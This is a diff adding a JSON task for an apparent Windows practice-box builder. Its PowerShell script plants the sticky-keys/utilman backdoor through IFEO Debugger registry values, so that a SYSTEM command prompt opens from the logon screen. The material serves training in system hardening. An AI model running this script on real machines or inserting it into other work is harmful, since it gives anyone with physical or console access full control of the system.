@@ -1,0 +1,10 @@
+{
+  "name": "sethc-utilman-shell-win",
+  "description": "Practice-box helper (Windows): the classic sticky-keys / accessibility backdoor -- IFEO Debugger entries make sethc.exe and utilman.exe launch cmd.exe, and a copy of cmd.exe is kept next to the originals. Anyone at the logon screen can press Shift five times for a SYSTEM prompt. Vars: none. Hardened state: no Debugger under the sethc/utilman IFEO keys and the copied shells are gone. Pairs with a powershell_json check. Idempotent.",
+  "platform": "windows",
+  "category": "misconfiguration",
+  "type": "powershell",
+  "run_as": "Administrator",
+  "script": "$d = 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options'\nforeach ($exe in 'sethc.exe','utilman.exe') {\n    $k = Join-Path $d $exe\n    if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }\n    Set-ItemProperty -Path $k -Name Debugger -Value 'C:\\Windows\\System32\\cmd.exe' -Type String\n}\nCopy-Item 'C:\\Windows\\System32\\cmd.exe' 'C:\\Windows\\System32\\sethc.exe.bak' -Force -ErrorAction Ignore\nWrite-Output 'sethc/utilman IFEO shell planted'\n",
+  "depends_on": []
+}
